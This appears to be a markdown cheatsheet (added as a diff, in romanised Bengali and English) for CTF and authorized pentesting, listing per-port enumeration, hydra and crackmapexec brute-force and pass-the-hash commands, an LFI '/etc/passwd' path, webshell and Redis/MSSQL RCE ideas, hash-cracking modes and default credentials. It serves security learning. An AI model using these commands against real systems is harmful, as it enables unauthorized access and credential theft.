@@ -1,0 +1,382 @@
+# 🛡️ CTF Services Enumeration & Exploitation Cheatsheet
+
+> Common port/service gula open pele ki korbe, kivabe enumerate korbe, ar
+> auth/password badha ashle credential kemne acquire korbe — ekhanে shob.
+> Practice/CTF (TryHackMe, HTB, OverTheWire) ar authorized pentest-er jonno.
+
+**Legend:** `TARGET` = victim IP · `WORDLIST` = `/usr/share/wordlists/rockyou.txt`
+
+---
+
+## 📑 Table of Contents
+- [0. Recon — shuru ekhane](#0-recon--shuru-ekhane)
+- [21 — FTP](#21--ftp)
+- [22 — SSH](#22--ssh)
+- [23 — Telnet](#23--telnet)
+- [25 — SMTP](#25--smtp)
+- [53 — DNS](#53--dns)
+- [80 / 443 — HTTP(S)](#80--443--https)
+- [110 / 143 — POP3 / IMAP](#110--143--pop3--imap)
+- [139 / 445 — SMB](#139--445--smb)
+- [161 — SNMP](#161--snmp)
+- [389 — LDAP](#389--ldap)
+- [1433 — MSSQL](#1433--mssql)
+- [2049 — NFS](#2049--nfs)
+- [3306 — MySQL](#3306--mysql)
+- [3389 — RDP](#3389--rdp)
+- [5432 — PostgreSQL](#5432--postgresql)
+- [5900 — VNC](#5900--vnc)
+- [6379 — Redis](#6379--redis)
+- [🔑 Credential Acquisition (sob-jaygar jonno)](#-credential-acquisition-sob-jaygar-jonno)
+- [🧩 Hash Cracking](#-hash-cracking)
+- [📜 Default Credentials](#-default-credentials)
+
+---
+
+## 0. Recon — shuru ekhane
+
+```bash
+# fast full-port scan
+nmap -p- --min-rate 5000 -T4 TARGET -oN ports.txt
+
+# open port gula te version + default scripts
+nmap -sC -sV -p 21,22,80,445 TARGET -oN services.txt
+
+# UDP (SNMP, DNS miss korona)
+sudo nmap -sU --top-ports 20 TARGET
+
+# vuln scan
+nmap --script vuln -p <ports> TARGET
+```
+**Rule:** protita open service-er **version note koro** → `searchsploit <service> <version>` → known exploit ache kina dekho.
+
+---
+
+## 21 — FTP
+
+**Enumerate:**
+```bash
+nmap -sV --script ftp-* -p21 TARGET
+```
+**Anonymous login (always try first):**
+```bash
+ftp TARGET        # user: anonymous | pass: (blank/anonymous)
+# bhitore:
+ls -la ; binary ; get <file> ; mget * ; put shell.php
+```
+**Known exploit example:** vsftpd 2.3.4 → backdoor (instant root) → `searchsploit vsftpd`
+
+**Password badha?** → brute force:
+```bash
+hydra -L users.txt -P WORDLIST ftp://TARGET
+```
+
+---
+
+## 22 — SSH
+
+**Enumerate:**
+```bash
+nmap -sV --script ssh-auth-methods,ssh2-enum-algos -p22 TARGET
+```
+**Access:**
+```bash
+ssh user@TARGET                      # password login
+ssh -i id_rsa user@TARGET            # key login (chmod 600 id_rsa age)
+```
+**Password/key badha?**
+```bash
+# password brute force
+hydra -l user -P WORDLIST ssh://TARGET -t 4
+
+# passphrase-protected private key crack
+ssh2john id_rsa > key.hash
+john --wordlist=WORDLIST key.hash
+john --show key.hash
+```
+> Note: SSH brute force slow + fail2ban thakte pare। Key/credential onno jayga (FTP, web, SMB) theke pele preferred।
+
+---
+
+## 23 — Telnet
+
+```bash
+nmap -sV --script telnet-* -p23 TARGET
+telnet TARGET              # default/weak creds try
+hydra -L users.txt -P WORDLIST telnet://TARGET
+```
+Plaintext protocol — traffic sniff koreo creds pawa jay।
+
+---
+
+## 25 — SMTP
+
+**User enumeration (valid username ber kora):**
+```bash
+nmap --script smtp-enum-users,smtp-commands -p25 TARGET
+smtp-user-enum -M VRFY -U users.txt -t TARGET
+```
+Paowa username gula SSH/FTP/web brute force-e kaje debe।
+
+---
+
+## 53 — DNS
+
+```bash
+# zone transfer (pura domain dump)
+dig axfr @TARGET domain.thm
+# subdomain brute
+dnsenum domain.thm
+gobuster dns -d domain.thm -w subdomains.txt
+```
+`/etc/hosts`-e `TARGET domain.thm` add korte bhulo na।
+
+---
+
+## 80 / 443 — HTTP(S)
+
+**Enumerate:**
+```bash
+whatweb http://TARGET
+nikto -h http://TARGET
+# directory brute force
+gobuster dir -u http://TARGET -w /usr/share/wordlists/dirb/common.txt -x php,txt,html
+feroxbuster -u http://TARGET
+# vhost / subdomain
+gobuster vhost -u http://TARGET -w subdomains.txt
+```
+**Check korbe:** `robots.txt`, page source (Ctrl+U), `/admin`, default creds, CMS version (`searchsploit`)।
+
+**Login form brute force (hydra):**
+```bash
+# POST form — field name ar fail string form theke ber koro
+hydra -l admin -P WORDLIST TARGET http-post-form \
+  "/admin/:user=^USER^&pass=^PASS^:F=invalid"
+```
+- part1 = form `action=` | part2 = input der `name=` | part3 = `F=`fail-text (`S=`success-text)
+
+**Common web vulns:** SQLi (`sqlmap -u "...?id=1"`), LFI (`?page=../../../../etc/passwd`), file upload → webshell, command injection।
+
+---
+
+## 110 / 143 — POP3 / IMAP
+
+```bash
+nmap -sV --script pop3-*,imap-* -p110,143 TARGET
+hydra -l user -P WORDLIST pop3://TARGET
+```
+Mailbox-e credential/flag thakte pare।
+
+---
+
+## 139 / 445 — SMB
+
+**Enumerate (most important in CTF):**
+```bash
+enum4linux -a TARGET
+smbclient -L //TARGET/ -N              # share list, no password
+nmap --script smb-enum-shares,smb-enum-users,smb-vuln-* -p445 TARGET
+```
+**Share access:**
+```bash
+smbclient //TARGET/share -N            # anonymous
+smbclient //TARGET/share -U user
+# bhitore: ls ; get <file> ; put <file>
+```
+**Known exploits:** EternalBlue (MS17-010) → `nmap --script smb-vuln-ms17-010`, SMBGhost।
+
+**Password badha?**
+```bash
+hydra -L users.txt -P WORDLIST smb://TARGET
+crackmapexec smb TARGET -u users.txt -p WORDLIST
+# hash pele pass-the-hash:
+crackmapexec smb TARGET -u user -H <NTLM-hash>
+```
+
+---
+
+## 161 — SNMP (UDP)
+
+```bash
+snmpwalk -v2c -c public TARGET          # 'public' = default community string
+onesixtyone -c communities.txt TARGET
+snmp-check TARGET
+```
+SNMP-e prai username, process, config, even password leak hoy।
+
+---
+
+## 389 — LDAP
+
+```bash
+nmap --script ldap-search -p389 TARGET
+ldapsearch -x -H ldap://TARGET -b "dc=domain,dc=thm"
+```
+User/domain info dump — AD environment-e sona।
+
+---
+
+## 1433 — MSSQL
+
+```bash
+nmap --script ms-sql-info,ms-sql-empty-password -p1433 TARGET
+hydra -L users.txt -P WORDLIST mssql://TARGET
+# access:
+impacket-mssqlclient user:pass@TARGET
+# RCE: xp_cmdshell enable kore command run
+```
+
+---
+
+## 2049 — NFS
+
+```bash
+showmount -e TARGET                     # exported share dekho
+mkdir /mnt/nfs && sudo mount -t nfs TARGET:/share /mnt/nfs
+```
+**root squash off** thakle file ownership abuse kore privesc kora jay।
+
+---
+
+## 3306 — MySQL
+
+```bash
+nmap --script mysql-* -p3306 TARGET
+mysql -h TARGET -u root -p              # default: root/(blank)
+hydra -l root -P WORDLIST mysql://TARGET
+# bhitore: show databases; use x; select * from users;
+```
+`users` table-e hash pele → john/hashcat।
+
+---
+
+## 3389 — RDP
+
+```bash
+nmap --script rdp-* -p3389 TARGET
+hydra -l administrator -P WORDLIST rdp://TARGET
+xfreerdp /u:user /p:pass /v:TARGET      # connect
+```
+
+---
+
+## 5432 — PostgreSQL
+
+```bash
+hydra -l postgres -P WORDLIST postgres://TARGET
+psql -h TARGET -U postgres              # default postgres/postgres
+```
+
+---
+
+## 5900 — VNC
+
+```bash
+nmap --script vnc-* -p5900 TARGET
+hydra -P WORDLIST vnc://TARGET          # VNC-te username lage na usually
+vncviewer TARGET:5900
+```
+
+---
+
+## 6379 — Redis
+
+```bash
+redis-cli -h TARGET                     # prai no-auth!
+# bhitore: INFO ; CONFIG GET dir ; KEYS *
+```
+Unauth Redis → SSH key write ba webshell drop kore RCE।
+
+---
+
+## 🔑 Credential Acquisition (sob-jaygar jonno)
+
+### Brute force tools
+```bash
+# hydra — general (protocol badle shudhu module)
+hydra -L users.txt -P WORDLIST <proto>://TARGET
+# proto: ssh, ftp, smb, mysql, rdp, http-post-form, http-get...
+hydra -l admin -P WORDLIST TARGET http-post-form "/login:u=^USER^&p=^PASS^:F=fail"
+
+# medusa (alternative)
+medusa -h TARGET -U users.txt -P WORDLIST -M ssh
+
+# crackmapexec — SMB/WinRM/MSSQL spray
+crackmapexec smb TARGET -u users.txt -p WORDLIST
+```
+
+### Username list banano
+```bash
+# web/source/SMTP theke paowa naam, ba:
+cewl http://TARGET -w custom_words.txt      # site theke word scrape
+# common: admin, root, user, <company name>, box-e paowa naam
+```
+
+### Credential kothay khuji (CTF)
+- FTP/SMB/NFS anonymous share-e config/backup file
+- Web page source, `robots.txt`, comments, `/backup`, `.git`
+- Database `users` table
+- SNMP walk output
+- Downloaded file: `cat`, `strings`, `grep -ri pass`
+- Stego image: `steghide`, `binwalk`, `exiftool`
+- Reused password — ek jaygar pass onno service-e try koro!
+
+---
+
+## 🧩 Hash Cracking
+
+```bash
+# hash type identify
+haiti <hash>            # best, -m mode o dey
+hashid <hash>
+
+# hashcat
+hashcat -m <mode> -a 0 hash.txt WORDLIST -r /usr/share/hashcat/rules/best64.rule
+hashcat -m <mode> hash.txt --show
+
+# john
+john --wordlist=WORDLIST hash.txt
+john --show hash.txt
+```
+**Common `-m` modes:** MD5=`0` · SHA1=`100` · SHA256=`1400` · sha512crypt`$6$`=`1800` · md5crypt`$1$`=`500` · bcrypt`$2*$`=`3200` · NTLM=`1000` · NetNTLMv2=`5600` · WPA=`22000` · SSH key=`22921`
+
+**Salted (salt alada):** `hash:salt` format → sha1(pass.salt)=`110`, sha1(salt.pass)=`120`, md5(pass.salt)=`10`, md5(salt.pass)=`20`
+
+**Special converters (→ john hash):**
+```bash
+ssh2john id_rsa > h       # SSH private key passphrase
+zip2john file.zip > h     # zip password
+rar2john file.rar > h
+office2john file.docx > h # Office doc
+```
+
+---
+
+## 📜 Default Credentials
+
+| Service | Default |
+|---|---|
+| MySQL | `root` / (blank) |
+| PostgreSQL | `postgres` / `postgres` |
+| Tomcat | `tomcat` / `tomcat`, `admin` / `admin` |
+| Jenkins | `admin` / `admin` |
+| phpMyAdmin | `root` / (blank) |
+| Redis | (no auth) |
+| SNMP | community `public` / `private` |
+| Router/IoT | `admin` / `admin`, `admin` / `password` |
+
+> First try always: **anonymous / default / blank** → tarpor brute force। Ekta service-e paowa password **onno service-e reuse** kore dekho — CTF-e khub common।
+
+---
+
+### 🧭 General CTF Methodology
+1. **Scan** — full port + version (`nmap -p- -sCV`)
+2. **Enumerate** — protita service, version note, anonymous/default try
+3. **Search** — `searchsploit <version>`, Google known CVE
+4. **Acquire creds** — anonymous → default → brute force → hash crack → reuse
+5. **Access** — login / exploit → foothold
+6. **Loot & pivot** — file, creds, flag → next service
+7. **Privesc** — `linpeas.sh` / `winPEAS.exe` → root/SYSTEM
+
+---
+*Made for learning. Only use on systems you own or are authorized to test.*
